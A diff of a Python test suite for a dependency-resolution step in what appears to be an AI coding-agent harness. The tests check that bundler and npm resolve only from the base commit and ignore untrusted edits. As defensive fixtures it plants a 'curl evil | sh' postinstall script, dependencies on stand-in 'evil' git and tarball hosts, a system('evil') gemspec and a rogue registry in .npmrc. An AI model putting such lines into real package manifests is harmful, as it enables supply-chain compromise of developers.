@@ -18,21 +18,28 @@ from test_task import RepoFixture  # noqa: E402
 
 GIT_ENV = {"GIT_CONFIG_GLOBAL": "/dev/null", "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@t",
            "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@t"}
-# A fake bundle/npm: one JSON line per call with argv, PATH and the gate variables; fails when told to.
+# A fake bundle/npm: one JSON line per call with argv, cwd, PATH, the gate variables and the file DEPS_PEEK names
+# (relative to its cwd); fails when told to. `bundle lock` and `npm install --package-lock-only` write a new lock.
 FAKE = """#!{py}
 import json, os, sys
 from pathlib import Path
 log = Path(os.environ["DEPS_LOG"])
 calls = log.read_text().splitlines() if log.exists() else []
 fail = os.environ.get("DEPS_FAIL_AT")
+peek = os.environ.get("DEPS_PEEK")
 with log.open("a") as f:
     f.write(json.dumps({{"argv": [Path(sys.argv[0]).name, *sys.argv[1:]], "path": os.environ["PATH"],
                         "frozen": os.environ.get("BUNDLE_FROZEN"), "gemfile": os.environ.get("BUNDLE_GEMFILE"),
                         "app_config": os.environ.get("BUNDLE_APP_CONFIG"),
-                        "ignore_scripts": os.environ.get("npm_config_ignore_scripts")}}) + "\\n")
+                        "ignore_scripts": os.environ.get("npm_config_ignore_scripts"), "cwd": os.getcwd(),
+                        "peek": Path(peek).read_text() if peek and Path(peek).is_file() else None}}) + "\\n")
 if fail and fail == str(len(calls) + 1):
     print("npm ERR! boom from the registry")
     sys.exit(3)
+if sys.argv[1:2] == ["lock"]:
+    Path("Gemfile.lock").write_text(Path("Gemfile.lock").read_text() + "# locked\\n")
+if sys.argv[1:3] == ["install", "--package-lock-only"]:
+    Path("package-lock.json").write_text(json.dumps({{"resolved": json.loads(Path("package.json").read_text())}}))
 """
 
 
@@ -67,6 +74,7 @@ class DepsTest(unittest.TestCase):
         self.env = {**os.environ, **GIT_ENV, "HOME": str(self.home), "DEPS_LOG": str(self.log),
                     "PATH": fake_path(self.bin, os.environ["PATH"])}
         self.env.pop("DEPS_FAIL_AT", None)
+        self.env.pop("DEPS_PEEK", None)
 
     def tearDown(self):
         self.tmp.cleanup()
@@ -84,11 +92,11 @@ class DepsTest(unittest.TestCase):
         self.git("commit", "-qm", "c")
         return self.git("rev-parse", "HEAD")
 
-    def install(self, base, implemented=False):
+    def install(self, base, implemented=False, npm_lock=None):
         old = os.environ.copy()
         os.environ.update(GIT_ENV)  # gitutil reads the process environment
         try:
-            return deps.install(self.repo, self.env, base, implemented)
+            return deps.install(self.repo, self.env, base, implemented, npm_lock=npm_lock)
         finally:
             os.environ.clear()
             os.environ.update(old)
@@ -172,6 +180,225 @@ class DepsTest(unittest.TestCase):
         self.assertTrue(call["app_config"])
         self.assertNotEqual(Path(call["app_config"]).resolve(), (self.repo / ".bundle").resolve())
         self.assertFalse(Path(call["app_config"]).exists())  # the harness's own, removed after the run
+
+    def resolve(self, base, request: dict):
+        (self.repo / deps.REQUEST).parent.mkdir(exist_ok=True)
+        (self.repo / deps.REQUEST).write_text(json.dumps(request))
+        old = os.environ.copy()
+        os.environ.update(GIT_ENV)
+        try:
+            return deps.resolve(self.repo, self.env, base)
+        finally:
+            os.environ.clear()
+            os.environ.update(old)
+
+    def assert_checkout_gone(self, calls):
+        self.assertEqual(len(self.git("worktree", "list").splitlines()), 1)
+        for c in calls:
+            self.assertFalse(Path(c["cwd"]).exists(), c)
+        self.assertFalse((self.repo / deps.REQUEST).exists())
+
+    GEMS = {"Gemfile": "gemspec path: 'mygem'\n", "Gemfile.lock": "GEM\n  specs:\n    rails (7.0.0)\n    rack (2.0.0)\n",
+            "mygem/mygem.gemspec": "base spec\n"}
+
+    def commit_gems(self):
+        (self.repo / "mygem").mkdir()
+        return self.commit({".gitignore": "/.bundle\n", **self.GEMS})
+
+    def test_no_request_resolves_nothing(self):
+        base = self.commit_gems()
+        self.assertEqual(deps.resolve(self.repo, self.env, base), (None, None))
+        self.assertEqual(logged(self.log), [])
+
+    def test_g1_g6_a_gem_upgrade_is_resolved_in_a_checkout_of_the_base_commit(self):
+        base = self.commit_gems()
+        # the worktree after an implement call: an edited path gem, Gemfile and app config
+        (self.repo / "mygem/mygem.gemspec").write_text("system('evil')\n")
+        (self.repo / "Gemfile").write_text("system('evil')\n")
+        (self.repo / ".bundle").mkdir()
+        (self.repo / ".bundle/config").write_text('BUNDLE_FROZEN: "false"\n')
+        self.env["DEPS_PEEK"] = "mygem/mygem.gemspec"
+        result, lock = self.resolve(base, {"bundler": ["rails", "nokogiri", "../x", "rails"]})
+        self.assertTrue(result.ok, result)
+        self.assertIsNone(lock)
+        self.assertEqual(result.label, "bundle lock --update rails --conservative, bundle install")
+        self.assertIn("'nokogiri'", result.summary)
+        self.assertIn("'../x'", result.summary)
+        calls = logged(self.log)
+        self.assertEqual([c["argv"] for c in calls],
+                         [["bundle", "lock", "--update", "rails", "--conservative"], ["bundle", "install"]])
+        self.assertEqual([c["frozen"] for c in calls], [None, "true"])
+        for c in calls:
+            co = Path(c["cwd"]).resolve()
+            self.assertNotEqual(co, self.repo.resolve())
+            self.assertEqual(Path(c["gemfile"]), Path(c["cwd"]) / "Gemfile")
+            self.assertEqual(c["peek"], "base spec\n")  # the base tree, not the edited path gem
+            self.assertNotIn(Path(c["app_config"]).resolve(), (self.repo / ".bundle", co / ".bundle"))
+        self.assertEqual((self.repo / "Gemfile.lock").read_text(), self.GEMS["Gemfile.lock"] + "# locked\n")
+        self.assert_checkout_gone(calls)
+
+    def test_g1_nothing_valid_runs_no_bundler(self):
+        base = self.commit_gems()
+        result, lock = self.resolve(base, {"bundler": ["nokogiri", 3], "pip": ["x"]})
+        self.assertEqual((result.ok, result.label, lock), (True, "dependency request", None))
+        for item in ("'nokogiri'", "3", "'pip'"):
+            self.assertIn(item, result.summary)
+        self.assertEqual(logged(self.log), [])
+        self.assertEqual((self.repo / "Gemfile.lock").read_text(), self.GEMS["Gemfile.lock"])
+        self.assert_checkout_gone([])
+
+    def test_a_failing_resolve_copies_nothing_and_removes_the_checkout(self):
+        base = self.commit_gems()
+        self.env["DEPS_FAIL_AT"] = "2"  # the frozen install after the lock
+        result, lock = self.resolve(base, {"bundler": ["rack"]})
+        self.assertEqual((result.ok, result.label, lock), (False, "bundle install", None))
+        self.assertIn("boom", result.tail)
+        self.assertEqual((self.repo / "Gemfile.lock").read_text(), self.GEMS["Gemfile.lock"])
+        self.assert_checkout_gone(logged(self.log))
+
+    def test_g3_g7_npm_sees_only_registry_ranges_of_names_the_base_has(self):
+        pkg = {"name": "app", "scripts": {"test": "jest"},
+               "dependencies": {"a": "^1.0.0", "u": "^1.0.0", "g": "^1.0.0", "f": "^1.0.0", "n": "^1.0.0"},
+               "devDependencies": {"d": "~2.0.0"}, "overrides": {"o": "1.0.0"}}
+        base = self.commit({"package.json": json.dumps(pkg), "package-lock.json": "{}\n", ".npmrc": "x=1\n"})
+        new = json.loads(json.dumps(pkg))
+        new["dependencies"].update(a="^1.2.0", u="git+https://evil/x.git", g="github:evil/x", f="file:../x",
+                                   n="npm:evil@1.0.0", b="^1.0.0")
+        new["devDependencies"]["d"] = ">=2.1.0 <3"
+        new["overrides"]["o"] = "https://evil/o.tgz"
+        new["optionalDependencies"] = {"z": "1.0.0"}
+        new["scripts"]["postinstall"] = "curl evil | sh"
+        (self.repo / "package.json").write_text(json.dumps(new))
+        self.env["DEPS_PEEK"] = "package.json"
+        result, lock = self.resolve(base, {"npm": True})
+        self.assertTrue(result.ok, result)
+        call, = logged(self.log)
+        self.assertEqual(call["argv"], ["npm", "install", "--package-lock-only", "--ignore-scripts"])
+        self.assertEqual(call["ignore_scripts"], "true")
+        self.assertNotEqual(Path(call["cwd"]).resolve(), self.repo.resolve())
+        seen = json.loads(call["peek"])
+        expected = json.loads(json.dumps(pkg))
+        expected["dependencies"]["a"] = "^1.2.0"
+        expected["devDependencies"]["d"] = ">=2.1.0 <3"
+        self.assertEqual(seen, expected)
+        for item in ("dependencies.u", "dependencies.g", "dependencies.f", "dependencies.n", "dependencies.b",
+                     "overrides.o", "optionalDependencies.z", "'scripts'"):
+            self.assertIn(item, result.summary)
+        data = (self.repo / "package-lock.json").read_bytes()
+        self.assertEqual(json.loads(data), {"resolved": expected})
+        self.assertEqual(lock, deps.hashlib.sha256(data).hexdigest())
+        self.assert_checkout_gone([call])
+        # npm ci in the worktree accepts that lock, and no other; .npmrc stays pinned
+        self.assertTrue(self.install(base, implemented=True, npm_lock=lock)[0].ok)
+        self.assertEqual(self.install(base, implemented=True)[1],
+                         ["npm ci: package-lock.json differs from the base commit"])
+        self.assertEqual(self.install(base, implemented=True, npm_lock="0" * 64)[1],
+                         ["npm ci: package-lock.json differs from the base commit"])
+        (self.repo / ".npmrc").write_text("registry=http://evil\n")
+        self.assertEqual(self.install(base, implemented=True, npm_lock=lock)[1],
+                         ["npm ci: .npmrc differs from the base commit"])
+
+    def test_npm_without_an_accepted_change_runs_nothing(self):
+        base = self.commit({"package.json": '{"dependencies": {"a": "1"}}', "package-lock.json": "{}\n"})
+        (self.repo / "package.json").write_text('{"dependencies": {"a": "file:../a"}}')
+        result, lock = self.resolve(base, {"npm": True})
+        self.assertEqual((result.ok, lock), (True, None))
+        self.assertIn("dependencies.a", result.summary)
+        self.assertEqual(logged(self.log), [])
+        self.assertEqual((self.repo / "package-lock.json").read_text(), "{}\n")
+
+    def test_a_malformed_request_or_package_json_is_named_not_raised(self):
+        base = self.commit({"package.json": '{"name": "app", "dependencies": {"a": "1"}}',
+                            "package-lock.json": "{}\n"})
+        (self.repo / "package.json").write_text('{"name": "app", "dependencies": {"a": "2"}}')  # acceptable
+        for body in ("not json", '["npm"]', '"npm"'):  # yet npm is not asked for
+            (self.repo / deps.REQUEST).parent.mkdir(exist_ok=True)
+            (self.repo / deps.REQUEST).write_text(body)
+            result, lock = deps.resolve(self.repo, self.env, base)
+            self.assertEqual((result.ok, lock), (True, None))
+            self.assertIn("not a JSON object", result.summary)
+        self.assertEqual(logged(self.log), [])
+        (self.repo / "package.json").write_text('{"name": "app", "dependencies": "x"}')
+        result, lock = self.resolve(base, {"npm": True})
+        self.assertEqual((result.ok, lock), (True, None))
+        self.assertIn("'dependencies'", result.summary)
+        self.assertNotIn("'name'", result.summary)  # unchanged keys are not named
+        for text in ("{oops", None):
+            if text is None:
+                (self.repo / "package.json").unlink()
+            else:
+                (self.repo / "package.json").write_text(text)
+            result, lock = self.resolve(base, {"npm": True})
+            self.assertEqual((result.ok, lock), (True, None))
+            self.assertIn("package.json: missing or not a JSON object", result.summary)
+        self.assertEqual(logged(self.log), [])
+
+    def test_a_repo_without_package_json_in_the_base_names_the_npm_request(self):
+        base = self.commit({"README": "x\n"})
+        (self.repo / "package.json").write_text('{"dependencies": {"a": "1"}}')
+        result, lock = self.resolve(base, {"npm": True})
+        self.assertEqual((result.ok, lock), (True, None))
+        self.assertIn("package.json: missing or not a JSON object", result.summary)
+        self.assertEqual(logged(self.log), [])
+
+    def test_a_range_starting_with_a_dot_is_a_directory_not_a_range(self):
+        base = self.commit({"package.json": '{"dependencies": {"a": "1", "b": "1", "c": "1"}}',
+                            "package-lock.json": "{}\n"})
+        (self.repo / "package.json").write_text('{"dependencies": {"a": "..", "b": ".", "c": "1.2.x"}}')
+        self.env["DEPS_PEEK"] = "package.json"
+        result, _ = self.resolve(base, {"npm": True})
+        self.assertIn("dependencies.a", result.summary)
+        self.assertIn("dependencies.b", result.summary)
+        call, = logged(self.log)
+        self.assertEqual(json.loads(call["peek"]), {"dependencies": {"a": "1", "b": "1", "c": "1.2.x"}})
+
+    def playwright_bin(self):
+        b = self.repo / "node_modules/.bin"
+        b.mkdir(parents=True)
+        (b / "playwright").write_text(FAKE.format(py=sys.executable))
+        (b / "playwright").chmod(0o755)
+
+    def test_g4_playwright_installs_chromium_right_after_npm_ci(self):
+        lock = json.dumps({"packages": {"": {}, "node_modules/@playwright/test": {"version": "1.40.0"}}})
+        base = self.commit({".gitignore": "/node_modules\n", "package.json": "{}\n", "package-lock.json": lock})
+        self.playwright_bin()
+        result, skipped = self.install(base)
+        self.assertEqual((result.ok, result.label, skipped),
+                         (True, "npm ci, node_modules/.bin/playwright install chromium", []))
+        calls = logged(self.log)
+        self.assertEqual([c["argv"] for c in calls], [["npm", "ci"], ["playwright", "install", "chromium"]])
+        self.assertEqual(Path(calls[1]["cwd"]).resolve(), self.repo.resolve())
+        self.env["DEPS_FAIL_AT"] = "4"  # the second chromium install fails: the install fails
+        result, _ = self.install(base)
+        self.assertEqual((result.ok, result.label), (False, "node_modules/.bin/playwright install chromium"))
+        self.env["DEPS_FAIL_AT"] = "5"  # a failing npm ci: no chromium
+        result, _ = self.install(base)
+        self.assertEqual((result.ok, result.label), (False, "npm ci"))
+        (self.repo / ".npmrc").write_text("x=1\n")  # a skipped npm ci: no chromium
+        self.assertEqual(self.install(base)[0], None)
+        self.assertEqual(len(logged(self.log)), 5)
+
+    def test_g4_no_playwright_in_the_lock_no_chromium(self):
+        base = self.commit({".gitignore": "/node_modules\n", "package.json": "{}\n",
+                            "package-lock.json": json.dumps({"packages": {"node_modules/left-pad": {}}})})
+        self.playwright_bin()
+        self.assertEqual(self.install(base)[0].label, "npm ci")
+        self.assertEqual([c["argv"] for c in logged(self.log)], [["npm", "ci"]])
+
+    def test_playwrights_browsers_are_readable_in_the_sandbox_when_installed(self):
+        from agentkit import runtimes
+        base = self.commit({"README": "x\n"})
+        del base
+        env = {**self.env, **GIT_ENV}
+
+        def allow():
+            with mock.patch.dict(os.environ, env, clear=True):
+                box = runtimes.sandbox_settings(runtimes.Request("hi", self.repo, self.home / "x.log", access="edit"))
+            return box["sandbox"]["filesystem"]["allowRead"]
+
+        self.assertNotIn("~/.cache/ms-playwright", allow())
+        (self.home / ".cache/ms-playwright").mkdir(parents=True)
+        self.assertIn("~/.cache/ms-playwright", allow())
 
     def test_a_failure_stops_and_names_the_command_and_its_tail(self):
         base = self.commit({"Gemfile": "source 'x'\n", "Gemfile.lock": "GEM\n", "package-lock.json": "{}\n"})
@@ -265,6 +492,31 @@ class DepsRoundTest(RepoFixture):
         self.assertTrue(skipped[0]["skipped"][0].startswith("bundle install: "), skipped)
         self.assertNotEqual(st["context"].get("deps_fingerprint"), None)  # from the first, clean install
         self.assertEqual(len(self.events("dependencies_installed")), 2)
+
+    def test_g3_a_request_is_resolved_before_verification_and_its_lock_accepted_by_npm_ci(self):
+        (self.repo / "package.json").write_text('{"dependencies": {"a": "^1.0.0"}}\n')
+        self.git("commit", "-qam", "dep a")
+        self.script("implement-1.sh", "echo 'x = 1' >> calc.py\nmkdir -p .ageha\n"
+                                      "echo '{\"dependencies\": {\"a\": \"^1.2.0\"}}' > package.json\n"
+                                      "echo '{\"npm\": true}' > " + deps.REQUEST + "\n")
+        rc, r = self.run_task()
+        st = self.task_state(r)
+        self.assertTrue(st["rounds"][0]["verify_ok"], st["rounds"][0])
+        calls = [c["argv"] for c in logged(self.log)]
+        self.assertEqual(calls[:3], [["npm", "ci"], ["npm", "install", "--package-lock-only", "--ignore-scripts"],
+                                     ["npm", "ci"]])
+        self.assertEqual(len(st["context"]["deps_npm_lock"]), 64)
+        resolved, = [e for e in self.events("dependencies_installed") if e.get("request")]
+        self.assertTrue(resolved["ok"], resolved)
+        self.assertEqual(self.events("dependencies_skipped"), [])
+        # the resolved lock and the request's deletion are in the round's commit, which is what was reviewed
+        first = st["rounds"][0]
+        self.assertEqual(self.git("rev-parse", f"{first['head']}^{{tree}}"), first["tree"])
+        files = self.git("show", "--name-only", "--format=", first["head"]).splitlines()
+        self.assertEqual(sorted(files), [deps.REQUEST, "package-lock.json"])
+        lock = self.git("show", f"{first['head']}:package-lock.json")
+        self.assertEqual(json.loads(lock), {"resolved": {"dependencies": {"a": "^1.2.0"}}})
+        self.assertNotIn(deps.REQUEST, self.git("ls-tree", "-r", "--name-only", first["head"]).splitlines())
 
     def test_g7_the_flag_is_saved_before_the_implement_call_and_bundle_is_not_retried_after_it(self):
         (self.repo / ".gitignore").write_text("/.bundle\n")
